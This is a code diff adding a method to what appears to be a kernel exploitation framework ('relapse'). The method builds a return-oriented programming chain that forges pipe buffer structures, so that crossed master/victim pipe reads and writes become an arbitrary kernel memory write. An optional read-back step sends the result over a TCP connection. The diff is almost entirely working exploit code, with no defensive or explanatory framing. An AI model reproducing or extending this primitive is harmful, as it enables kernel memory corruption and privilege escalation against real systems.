@@ -1401,6 +1401,89 @@ class RelapseStageMixin:
                        conn_fd_loc=self.CONN_FD_LOC)
         return r.build(auto_ending=False)
 
+    def stage_pipe_kw32_batch(self, writes, pipe_fds, verify_addr=0):
+        """Write multiple (addr, u32_value) pairs via crossed pipe R/W.
+        pipe_fds = (master_rd, master_wr, victim_rd, victim_wr).
+        If verify_addr is set, reads 8 bytes from it after all writes
+        and sends the result back (8B) for verification.
+        Otherwise sends a 4-byte zero ack."""
+        mrd, mwr, _vrd, vwr = pipe_fds
+        print(f'[relapse] Stage: pipe_kw32_batch ({len(writes)} writes)')
+        r = self._new_rop()
+        self._diag_marker(r, b'S:PKW32B')
+        S = self.SCRATCH
+        PIPEBUF = S + 0x1A00   # 24 bytes for pipebuf struct
+        VALSLOT = S + 0x1A18   # 4 bytes for the write value
+
+        for addr, val in writes:
+            # Build pipebuf: {cnt=4, in=0, out=0, size=0x4000, buffer=addr}
+            r.pop_rax(4)
+            r.pop_rdi(PIPEBUF); r.store()         # cnt = 4
+            r.pop_rax(0)
+            r.pop_rdi(PIPEBUF + 4); r.store()     # in = 0
+            r.pop_rdi(PIPEBUF + 8); r.store()     # out = 0
+            r.pop_rax(0x4000)
+            r.pop_rdi(PIPEBUF + 12); r.store()    # size = 0x4000
+            r.pop_rax(addr & 0xFFFFFFFF)
+            r.pop_rdi(PIPEBUF + 16); r.store()    # buffer lo
+            r.pop_rax((addr >> 32) & 0xFFFFFFFF)
+            r.pop_rdi(PIPEBUF + 20); r.store()    # buffer hi
+
+            # flush: write(master_wr, pipebuf, 24)
+            r.align()
+            r.set_args(mwr, PIPEBUF, 24)
+            r.call_lk('write')
+
+            # flush: read(master_rd, pipebuf, 24)
+            r.align()
+            r.set_args(mrd, PIPEBUF, 24)
+            r.call_lk('read')
+
+            # Store value, write(victim_wr, &value, 4)
+            r.pop_rax(val & 0xFFFFFFFF)
+            r.pop_rdi(VALSLOT); r.store()
+            r.align()
+            r.set_args(vwr, VALSLOT, 4)
+            r.call_lk('write')
+
+        if verify_addr:
+            # Read 8 bytes from verify_addr via pipe
+            r.pop_rax(8)
+            r.pop_rdi(PIPEBUF); r.store()
+            r.pop_rax(0)
+            r.pop_rdi(PIPEBUF + 4); r.store()
+            r.pop_rdi(PIPEBUF + 8); r.store()
+            r.pop_rax(0x4000)
+            r.pop_rdi(PIPEBUF + 12); r.store()
+            r.pop_rax(verify_addr & 0xFFFFFFFF)
+            r.pop_rdi(PIPEBUF + 16); r.store()
+            r.pop_rax((verify_addr >> 32) & 0xFFFFFFFF)
+            r.pop_rdi(PIPEBUF + 20); r.store()
+
+            vrd = pipe_fds[2]
+            r.align()
+            r.set_args(mwr, PIPEBUF, 24)
+            r.call_lk('write')
+            r.align()
+            r.set_args(mrd, PIPEBUF, 24)
+            r.call_lk('read')
+            r.align()
+            r.set_args(vrd, VALSLOT, 8)
+            r.call_lk('read')
+
+            buf_slot = r.tcp_send(8)
+            r.set(buf_slot, VALSLOT)
+        else:
+            # Just send 4 bytes ack
+            r.pop_rax(0)
+            r.pop_rdi(VALSLOT); r.store()
+            buf_slot = r.tcp_send(4)
+            r.set(buf_slot, VALSLOT)
+
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE,
+                       conn_fd_loc=self.CONN_FD_LOC)
+        return r.build(auto_ending=False)
+
     def stage_kexp_join(self, pthread_handle):
         """Call pthread_join on the kexp thread. Returns 8B: [join_rv(8)]."""
         print(f'[relapse] Stage: kexp_join (handle=0x{pthread_handle:x})')
